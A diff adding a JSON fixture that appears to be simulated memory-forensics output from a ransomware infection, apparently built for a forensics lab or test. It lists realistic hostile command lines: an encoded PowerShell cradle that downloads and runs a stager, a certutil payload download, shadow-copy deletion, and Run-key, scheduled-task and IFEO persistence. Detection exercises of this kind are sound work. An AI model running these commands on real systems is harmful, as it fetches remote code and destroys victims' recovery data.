@@ -1,0 +1,436 @@
+{
+  "source_file": "ransomware_medium_lolbins.mem",
+  "metadata": {
+    "image_date": "2024-05-12 16:45:00",
+    "suggested_profile": "Win10x64_19041"
+  },
+
+  "processes": [
+    { "pid": 4,    "ppid": 0,   "name": "System",      "create_time": "2024-05-12 08:00:01" },
+    { "pid": 368,  "ppid": 4,   "name": "smss.exe",     "path": "C:\\Windows\\System32\\smss.exe",    "create_time": "2024-05-12 08:00:03" },
+    { "pid": 512,  "ppid": 368, "name": "csrss.exe",    "path": "C:\\Windows\\System32\\csrss.exe",   "create_time": "2024-05-12 08:00:05" },
+    { "pid": 580,  "ppid": 368, "name": "wininit.exe",  "path": "C:\\Windows\\System32\\wininit.exe", "create_time": "2024-05-12 08:00:05" },
+    { "pid": 660,  "ppid": 580, "name": "services.exe", "path": "C:\\Windows\\System32\\services.exe","create_time": "2024-05-12 08:00:06" },
+    { "pid": 668,  "ppid": 580, "name": "lsass.exe",    "path": "C:\\Windows\\System32\\lsass.exe",   "create_time": "2024-05-12 08:00:06" },
+    { "pid": 776,  "ppid": 660, "name": "svchost.exe",  "path": "C:\\Windows\\System32\\svchost.exe", "command_line": "C:\\Windows\\system32\\svchost.exe -k DcomLaunch -p",  "create_time": "2024-05-12 08:00:08" },
+    { "pid": 860,  "ppid": 660, "name": "svchost.exe",  "path": "C:\\Windows\\System32\\svchost.exe", "command_line": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p",     "create_time": "2024-05-12 08:00:09" },
+    { "pid": 1020, "ppid": 660, "name": "svchost.exe",  "path": "C:\\Windows\\System32\\svchost.exe", "command_line": "C:\\Windows\\system32\\svchost.exe -k LocalService -p","create_time": "2024-05-12 08:00:10" },
+    { "pid": 1200, "ppid": 660, "name": "spoolsv.exe",  "path": "C:\\Windows\\System32\\spoolsv.exe", "create_time": "2024-05-12 08:01:00" },
+    { "pid": 1640, "ppid": 776, "name": "explorer.exe", "path": "C:\\Windows\\explorer.exe",          "command_line": "C:\\Windows\\Explorer.EXE", "create_time": "2024-05-12 08:03:00" },
+    { "pid": 2100, "ppid": 1640,"name": "chrome.exe",   "path": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe", "create_time": "2024-05-12 08:20:00" },
+    { "pid": 2760, "ppid": 1640,"name": "EXCEL.EXE",    "path": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE", "create_time": "2024-05-12 09:00:00" },
+    { "pid": 2900, "ppid": 1640,"name": "Teams.exe",    "path": "C:\\Users\\Mark\\AppData\\Local\\Microsoft\\Teams\\current\\Teams.exe", "create_time": "2024-05-12 08:30:00" },
+    {
+      "pid": 3100, "ppid": 860, "name": "svchost.exe",
+      "path": "C:\\Windows\\System32\\svchost.exe",
+      "command_line": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p",
+      "create_time": "2024-05-12 14:10:00"
+    },
+    {
+      "pid": 3200, "ppid": 3100, "name": "powershell.exe",
+      "path": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "command_line": "powershell.exe -NoProfile -NonInteractive -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAiAGgAdAB0AHAAcwA6AC8ALwA5ADEALgAyADEAOQAuADIAOQAuADEAOAA4AC8AcwB0AGEAZwBlAHIALgBwAHMAMQAiACkA",
+      "create_time": "2024-05-12 14:10:05"
+    },
+    {
+      "pid": 3280, "ppid": 3200, "name": "certutil.exe",
+      "path": "C:\\Windows\\System32\\certutil.exe",
+      "command_line": "certutil.exe -urlcache -split -f http://91.219.29.188/update.cab C:\\ProgramData\\update.cab",
+      "create_time": "2024-05-12 14:11:00"
+    },
+    {
+      "pid": 3300, "ppid": 3200, "name": "wmic.exe",
+      "path": "C:\\Windows\\System32\\wbem\\wmic.exe",
+      "command_line": "wmic.exe shadowcopy delete /nointeractive",
+      "create_time": "2024-05-12 14:12:00"
+    },
+    {
+      "pid": 3350, "ppid": 3200, "name": "reg.exe",
+      "path": "C:\\Windows\\System32\\reg.exe",
+      "command_line": "reg.exe add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v WinUpdateHelper /t REG_SZ /d \"powershell.exe -w hidden -enc SQBFAFgA...\" /f",
+      "create_time": "2024-05-12 14:12:30"
+    },
+    {
+      "pid": 3380, "ppid": 3200, "name": "schtasks.exe",
+      "path": "C:\\Windows\\System32\\schtasks.exe",
+      "command_line": "schtasks.exe /create /sc minute /mo 30 /tn \"MicrosoftEdgeUpdateTaskMachineUA\" /tr \"powershell.exe -w hidden -enc SQBFAFgA...\" /ru SYSTEM /f",
+      "create_time": "2024-05-12 14:12:45"
+    },
+    {
+      "pid": 3450, "ppid": 3200, "name": "rundll32.exe",
+      "path": "C:\\Windows\\System32\\rundll32.exe",
+      "command_line": "rundll32.exe C:\\ProgramData\\update.cab,DllMain",
+      "create_time": "2024-05-12 14:13:00"
+    }
+  ],
+
+  "psscan_results": [
+    { "pid": 4,    "name": "System",        "offset": "0x80000000" },
+    { "pid": 660,  "name": "services.exe",  "offset": "0x81000000" },
+    { "pid": 1640, "name": "explorer.exe",  "offset": "0x82000000" },
+    { "pid": 3100, "name": "svchost.exe",   "offset": "0x83000000" },
+    { "pid": 3200, "name": "powershell.exe","offset": "0x84000000" },
+    { "pid": 3450, "name": "rundll32.exe",  "offset": "0x85000000" },
+    {
+      "pid": 3500, "ppid": 3450, "name": "svchost.exe", "offset": "0x86AAAAAA",
+      "create_time": "2024-05-12 14:13:10"
+    }
+  ],
+
+  "network_connections": [
+    {
+      "pid": 2100, "process_name": "chrome.exe",
+      "local_address": "192.168.1.30", "local_port": 51000,
+      "remote_address": "142.250.80.46", "remote_port": 443,
+      "protocol": "TCP", "state": "ESTABLISHED"
+    },
+    {
+      "pid": 860, "process_name": "svchost.exe",
+      "local_address": "192.168.1.30", "local_port": 49400,
+      "remote_address": "20.190.128.100", "remote_port": 443,
+      "protocol": "TCP", "state": "ESTABLISHED"
+    },
+    {
+      "pid": 3200, "process_name": "powershell.exe",
+      "local_address": "192.168.1.30", "local_port": 55200,
+      "remote_address": "91.219.29.188", "remote_port": 443,
+      "protocol": "TCP", "state": "ESTABLISHED"
+    },
+    {
+      "pid": 3280, "process_name": "certutil.exe",
+      "local_address": "192.168.1.30", "local_port": 55300,
+      "remote_address": "91.219.29.188", "remote_port": 80,
+      "protocol": "TCP", "state": "CLOSE_WAIT"
+    },
+    {
+      "pid": 3450, "process_name": "rundll32.exe",
+      "local_address": "192.168.1.30", "local_port": 55400,
+      "remote_address": "185.220.101.47", "remote_port": 8443,
+      "protocol": "TCP", "state": "ESTABLISHED"
+    },
+    {
+      "pid": 2900, "process_name": "Teams.exe",
+      "local_address": "192.168.1.30", "local_port": 50100,
+      "remote_address": "52.113.194.132", "remote_port": 443,
+      "protocol": "TCP", "state": "ESTABLISHED"
+    }
+  ],
+
+  "dns_cache": [
+    { "name": "windowsupdate-cdn.xyz",  "record_type": 1, "data": "91.219.29.188",  "ttl": 180  },
+    { "name": "ms-telemetry-svc.net",   "record_type": 1, "data": "185.220.101.47", "ttl": 120  },
+    { "name": "www.google.com",         "record_type": 1, "data": "142.250.80.46",  "ttl": 3600 },
+    { "name": "teams.microsoft.com",    "record_type": 1, "data": "52.113.194.132", "ttl": 3600 },
+    { "name": "update.microsoft.com",   "record_type": 1, "data": "20.190.128.100", "ttl": 3600 }
+  ],
+
+  "handles": [
+    {
+      "pid": 3450, "type": "File",
+      "name": "C:\\Users\\Mark\\Documents\\Project_Alpha.docx.enc"
+    },
+    {
+      "pid": 3450, "type": "File",
+      "name": "C:\\Users\\Mark\\Desktop\\RESTORE_FILES.txt"
+    },
+    {
+      "pid": 3200, "type": "Mutant",
+      "name": "\\BaseNamedObjects\\Globa1_PowerShell_Mutex_v2"
+    },
+    {
+      "pid": 3450, "type": "Mutant",
+      "name": "\\BaseNamedObjects\\Local\\rundll_crypt_B4C9D0E1"
+    },
+    {
+      "pid": 2100, "type": "File",
+      "name": "C:\\Users\\Mark\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Cache"
+    },
+    {
+      "pid": 668, "type": "File",
+      "name": "C:\\Windows\\System32\\lsass.exe"
+    }
+  ],
+
+  "vad_regions": [
+    {
+      "pid": 3450, "process_name": "rundll32.exe",
+      "start": "0x00300000", "end": "0x003FFFFF",
+      "tag": "VadS", "protection": "PAGE_EXECUTE_READWRITE",
+      "private_memory": true, "mapped_file": "",
+      "entropy": 7.71
+    },
+    {
+      "pid": 3500, "process_name": "svchost.exe",
+      "start": "0x00400000", "end": "0x0041FFFF",
+      "tag": "VadS", "protection": "PAGE_EXECUTE_READWRITE",
+      "private_memory": true, "mapped_file": "",
+      "entropy": 7.65
+    },
+    {
+      "pid": 3200, "process_name": "powershell.exe",
+      "start": "0x04000000", "end": "0x041FFFFF",
+      "tag": "Vad", "protection": "PAGE_EXECUTE_READ",
+      "private_memory": false, "mapped_file": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "entropy": 5.30
+    },
+    {
+      "pid": 1640, "process_name": "explorer.exe",
+      "start": "0x00700000", "end": "0x008FFFFF",
+      "tag": "Vad", "protection": "PAGE_EXECUTE_READ",
+      "private_memory": false, "mapped_file": "C:\\Windows\\explorer.exe",
+      "entropy": 5.10
+    }
+  ],
+
+  "suspicious_strings": [
+    {
+      "pid": 3200, "process_name": "powershell.exe",
+      "value": "IEX (New-Object Net.WebClient).DownloadString('https://91.219.29.188/stager.ps1')"
+    },
+    {
+      "pid": 3200, "process_name": "powershell.exe",
+      "value": "Add-Type -AssemblyName System.Security; [System.Security.Cryptography.AesManaged]"
+    },
+    {
+      "pid": 3450, "process_name": "rundll32.exe",
+      "value": "Your network has been encrypted. Contact us at ms-telemetry-svc.net/support"
+    },
+    {
+      "pid": 3280, "process_name": "certutil.exe",
+      "value": "http://91.219.29.188/update.cab"
+    }
+  ],
+
+  "crypto_materials": [
+    {
+      "key_type": "AES_KEY",
+      "location": "0x04100000",
+      "value": "B4C9D0E1F2A3B4C5D6E7F8A9B0C1D2E3",
+      "pid": 3200,
+      "process_name": "powershell.exe"
+    },
+    {
+      "key_type": "RSA_PUBLIC_KEY",
+      "location": "0x00380000",
+      "value": "MIIBIjANBgkqhkiG9w0BAQEFAAOCAQ8AMIIBCgKCAQEAz...",
+      "pid": 3450,
+      "process_name": "rundll32.exe"
+    }
+  ],
+
+  "modscan": [
+    { "name": "ntoskrnl.exe", "base": "0xFFFFF80012340000", "size": 1024000, "path": "C:\\Windows\\System32\\ntoskrnl.exe" },
+    { "name": "hal.dll",      "base": "0xFFFFF80013000000", "size": 98304,   "path": "C:\\Windows\\System32\\hal.dll"      },
+    { "name": "FLTMGR.SYS",   "base": "0xFFFFF88001000000", "size": 180224,  "path": "C:\\Windows\\System32\\drivers\\FLTMGR.SYS" }
+  ],
+
+  "modules": [
+    { "name": "ntoskrnl.exe", "base": "0xFFFFF80012340000", "size": 1024000, "path": "C:\\Windows\\System32\\ntoskrnl.exe" },
+    { "name": "hal.dll",      "base": "0xFFFFF80013000000", "size": 98304,   "path": "C:\\Windows\\System32\\hal.dll"      }
+  ],
+
+  "ssdt_entries": [
+    { "index": 1,  "service": "NtOpenProcess",       "address": "0xFFFFF80012345678", "module": "ntoskrnl.exe" },
+    { "index": 5,  "service": "NtCreateFile",         "address": "0xFFFFF80012399000", "module": "ntoskrnl.exe" },
+    { "index": 47, "service": "NtWriteVirtualMemory", "address": "0xFFFFF800123AA000", "module": "ntoskrnl.exe" },
+    { "index": 62, "service": "NtQuerySystemInformation", "address": "0xFFFFF800123BB000", "module": "ntoskrnl.exe" }
+  ],
+
+  "services": [
+    { "name": "DcomLaunch",          "display_name": "DCOM Server Process Launcher",  "state": "Running", "binary_path": "C:\\Windows\\system32\\svchost.exe -k DcomLaunch -p", "start_type": "Auto"   },
+    { "name": "Spooler",             "display_name": "Print Spooler",                  "state": "Running", "binary_path": "C:\\Windows\\System32\\spoolsv.exe",                  "start_type": "Auto"   },
+    { "name": "Schedule",            "display_name": "Task Scheduler",                 "state": "Running", "binary_path": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p",    "start_type": "Auto"   },
+    {
+      "name": "WinUpdateHelperSvc",
+      "display_name": "Windows Update Helper",
+      "state": "Running",
+      "binary_path": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p",
+      "start_type": "Auto"
+    }
+  ],
+
+  "registry_keys": [
+    {
+      "path": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+      "value_name": "WinUpdateHelper",
+      "value_data": "powershell.exe -NonInteractive -WindowStyle Hidden -w hidden -enc SQBFAFgA..."
+    },
+    {
+      "path": "HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\msconfig.exe",
+      "value_name": "Debugger",
+      "value_data": "C:\\ProgramData\\update.cab"
+    },
+    {
+      "path": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RecentDocs",
+      "value_name": "Project_Alpha.docx",
+      "value_data": "Project_Alpha.docx"
+    },
+    {
+      "path": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+      "value_name": "SecurityHealth",
+      "value_data": "C:\\Windows\\System32\\SecurityHealthSystray.exe"
+    }
+  ],
+
+  "scheduled_tasks": [
+    {
+      "task_name": "MicrosoftEdgeUpdateTaskMachineUA",
+      "path": "\\",
+      "state": "Ready",
+      "command": "powershell.exe -NonInteractive -WindowStyle Hidden -w hidden -enc SQBFAFgA..."
+    },
+    {
+      "task_name": "GoogleUpdateTaskMachineCore",
+      "path": "\\",
+      "state": "Ready",
+      "command": "C:\\Program Files (x86)\\Google\\Update\\GoogleUpdate.exe /c"
+    },
+    {
+      "task_name": "OneDrive Reporting Task-S-1-5-21",
+      "path": "\\",
+      "state": "Ready",
+      "command": "C:\\Users\\Mark\\AppData\\Local\\Microsoft\\OneDrive\\OneDriveStandaloneUpdater.exe"
+    }
+  ],
+
+  "wmi_subscriptions": [
+    {
+      "consumer": "CommandLineEventConsumer.Name=\"WinUpdateHelper\"",
+      "query": "SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System'",
+      "namespace": "root\\subscription",
+      "wmi_class": "__EventFilter"
+    }
+  ],
+
+  "filescan": [
+    { "offset": "0x1000", "name": "\\Device\\HarddiskVolume3\\ProgramData\\update.cab",                            "type": "File" },
+    { "offset": "0x2000", "name": "\\Device\\HarddiskVolume3\\Users\\Mark\\Desktop\\RESTORE_FILES.txt",             "type": "File" },
+    { "offset": "0x3000", "name": "\\Device\\HarddiskVolume3\\Users\\Mark\\Documents\\Project_Alpha.docx.enc",     "type": "File" },
+    { "offset": "0x4000", "name": "\\Device\\HarddiskVolume3\\Users\\Mark\\Documents\\Salary_Sheet.xlsx.enc",      "type": "File" },
+    { "offset": "0x5000", "name": "\\Device\\HarddiskVolume3\\Windows\\System32\\certutil.exe",                    "type": "File" },
+    { "offset": "0x6000", "name": "\\Device\\HarddiskVolume3\\Windows\\System32\\wbem\\wmic.exe",                  "type": "File" },
+    { "offset": "0x7000", "name": "\\Device\\HarddiskVolume3\\Users\\Mark\\AppData\\Local\\Temp\\stager.ps1",      "type": "File" }
+  ],
+
+  "yarascan": [
+    { "rule": "PS_Encoded_Download_Cradle",  "component": "Process:3200", "offset": "0x04100000", "data": "IEX DownloadString detected"    },
+    { "rule": "Ransom_Generic_Note",         "component": "Process:3450", "offset": "0x00380000", "data": "Your network has been encrypted" },
+    { "rule": "LOLBin_CertUtil_Download",    "component": "Process:3280", "offset": "0x00100000", "data": "certutil -urlcache detected"     }
+  ],
+
+  "mbrscan": [
+    { "offset": "0x0", "signature": "Windows Boot Manager (valid)", "stage": "Stage 1" }
+  ],
+
+  "dlls": [
+    { "pid": 3200, "dll_name": "ntdll.dll",      "path": "C:\\Windows\\System32\\ntdll.dll"      },
+    { "pid": 3200, "dll_name": "System.dll",      "path": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\System.dll" },
+    { "pid": 3450, "dll_name": "ntdll.dll",      "path": "C:\\Windows\\System32\\ntdll.dll"      },
+    { "pid": 3450, "dll_name": "crypt32.dll",     "path": "C:\\Windows\\System32\\crypt32.dll"    },
+    { "pid": 3450, "dll_name": "shell32.dll",     "path": "C:\\Windows\\System32\\shell32.dll"    },
+    { "pid": 1640, "dll_name": "ntdll.dll",      "path": "C:\\Windows\\System32\\ntdll.dll"      },
+    { "pid": 1640, "dll_name": "shell32.dll",     "path": "C:\\Windows\\System32\\shell32.dll"    }
+  ],
+
+  "mft": [
+    { "offset": "0x1000", "record": 3010, "path": "C:\\ProgramData\\update.cab",                            "created": "2024-05-12 14:11:05", "link": 1 },
+    { "offset": "0x2000", "record": 3011, "path": "C:\\Users\\Mark\\AppData\\Local\\Temp\\stager.ps1",      "created": "2024-05-12 14:10:10", "link": 1 },
+    { "offset": "0x3000", "record": 3012, "path": "C:\\Users\\Mark\\Desktop\\RESTORE_FILES.txt",             "created": "2024-05-12 14:13:30", "link": 1 },
+    { "offset": "0x4000", "record": 3013, "path": "C:\\Users\\Mark\\Documents\\Project_Alpha.docx.enc",     "created": "2024-05-12 14:13:40", "link": 1 },
+    { "offset": "0x5000", "record": 3014, "path": "C:\\Users\\Mark\\Documents\\Salary_Sheet.xlsx.enc",      "created": "2024-05-12 14:13:41", "link": 1 }
+  ],
+
+  "idt": [
+    { "index": 14, "address": "0xFFFFF80004000000", "module": "ntoskrnl.exe", "section": ".text" },
+    { "index": 33, "address": "0xFFFFF80004100000", "module": "ntoskrnl.exe", "section": ".text" }
+  ],
+
+  "gdt": [
+    { "selector": "0x10", "base": "0x00000000", "limit": "0xFFFFFFFF", "type": "Code" },
+    { "selector": "0x18", "base": "0x00000000", "limit": "0xFFFFFFFF", "type": "Data" }
+  ],
+
+  "shimcache": [
+    { "path": "C:\\Windows\\System32\\certutil.exe",     "modified": "2022-01-10 08:00:00", "size": 131072 },
+    { "path": "C:\\Windows\\System32\\wbem\\wmic.exe",   "modified": "2022-01-10 08:00:00", "size": 524288 },
+    { "path": "C:\\Windows\\System32\\schtasks.exe",     "modified": "2022-01-10 08:00:00", "size": 98304  },
+    { "path": "C:\\Windows\\System32\\reg.exe",          "modified": "2022-01-10 08:00:00", "size": 65536  },
+    { "path": "C:\\Windows\\System32\\rundll32.exe",     "modified": "2022-01-10 08:00:00", "size": 69632  },
+    { "path": "C:\\ProgramData\\update.cab",             "modified": "2024-05-12 14:11:05", "size": 204800 }
+  ],
+
+  "userassist": [
+    { "path": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "count": 3,  "last_run": "2024-05-12 14:10:05" },
+    { "path": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",     "count": 55, "last_run": "2024-05-12 08:20:00" },
+    { "path": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE", "count": 12, "last_run": "2024-05-12 09:00:00" }
+  ],
+
+  "callbacks": [
+    { "type": "PsSetCreateProcessNotifyRoutine", "callback": "0xFFFFF80012C10000", "module": "ntoskrnl.exe" },
+    { "type": "PsSetLoadImageNotifyRoutine",     "callback": "0xFFFFF80012C20000", "module": "ntoskrnl.exe" }
+  ],
+
+  "drivers": [
+    { "name": "ntoskrnl.exe", "base": "0xFFFFF80012340000", "size": 1024000, "path": "C:\\Windows\\System32\\ntoskrnl.exe"        },
+    { "name": "hal.dll",      "base": "0xFFFFF80013000000", "size": 98304,   "path": "C:\\Windows\\System32\\hal.dll"             },
+    { "name": "FLTMGR.SYS",   "base": "0xFFFFF88001000000", "size": 180224,  "path": "C:\\Windows\\System32\\drivers\\FLTMGR.SYS" }
+  ],
+
+  "timers": [
+    { "offset": "0x100", "timer": "0xFFFFF80000000001", "module": "ntoskrnl.exe", "due_time": "5000",  "period": 0    },
+    { "offset": "0x200", "timer": "0xFFFFF80000000002", "module": "ntoskrnl.exe", "due_time": "10000", "period": 1000 }
+  ],
+
+  "arp_cache": [
+    { "ip_address": "192.168.1.1",  "mac_address": "C8:7F:54:AA:BB:01", "type": "Dynamic", "interface": "Ethernet0" },
+    { "ip_address": "192.168.1.30", "mac_address": "00:0C:29:A1:B2:C3", "type": "Static",  "interface": "Ethernet0" }
+  ],
+
+  "environment_variables": [
+    { "key": "PATH",     "value": "C:\\Windows\\system32;C:\\Windows;C:\\Windows\\System32\\Wbem;C:\\Windows\\System32\\WindowsPowerShell\\v1.0" },
+    { "key": "TEMP",     "value": "C:\\Users\\Mark\\AppData\\Local\\Temp" },
+    { "key": "USERNAME", "value": "Mark"                                   },
+    { "key": "APPDATA",  "value": "C:\\Users\\Mark\\AppData\\Roaming"     }
+  ],
+
+  "entropy_regions": [
+    {
+      "pid": 3450, "process_name": "rundll32.exe",
+      "base_address": "0x00300000",
+      "entropy": 7.71,
+      "protection": "PAGE_EXECUTE_READWRITE"
+    },
+    {
+      "pid": 3500, "process_name": "svchost.exe",
+      "base_address": "0x00400000",
+      "entropy": 7.65,
+      "protection": "PAGE_EXECUTE_READWRITE"
+    },
+    {
+      "pid": 3200, "process_name": "powershell.exe",
+      "base_address": "0x04000000",
+      "entropy": 5.30,
+      "protection": "PAGE_EXECUTE_READ"
+    },
+    {
+      "pid": 1640, "process_name": "explorer.exe",
+      "base_address": "0x00700000",
+      "entropy": 4.95,
+      "protection": "PAGE_EXECUTE_READ"
+    }
+  ],
+
+  "threads": [
+    { "pid": 3200, "tid": 3201, "process_name": "powershell.exe", "start_address": "0x04001000", "priority": 8,  "state": "Running" },
+    { "pid": 3450, "tid": 3451, "process_name": "rundll32.exe",   "start_address": "0x00301000", "priority": 10, "state": "Running" },
+    { "pid": 3500, "tid": 3501, "process_name": "svchost.exe",    "start_address": "0x00401000", "priority": 8,  "state": "Running" },
+    { "pid": 1640, "tid": 1641, "process_name": "explorer.exe",   "start_address": "0x00701000", "priority": 6,  "state": "Waiting" }
+  ],
+
+  "process_privileges": [
+    { "privilege": "SeDebugPrivilege",        "description": "Debug programs",               "state": "Enabled"  },
+    { "privilege": "SeShutdownPrivilege",     "description": "Shut down the system",          "state": "Disabled" },
+    { "privilege": "SeChangeNotifyPrivilege", "description": "Bypass traverse checking",      "state": "Enabled"  },
+    { "privilege": "SeImpersonatePrivilege",  "description": "Impersonate a client after authentication", "state": "Enabled" }
+  ]
+}
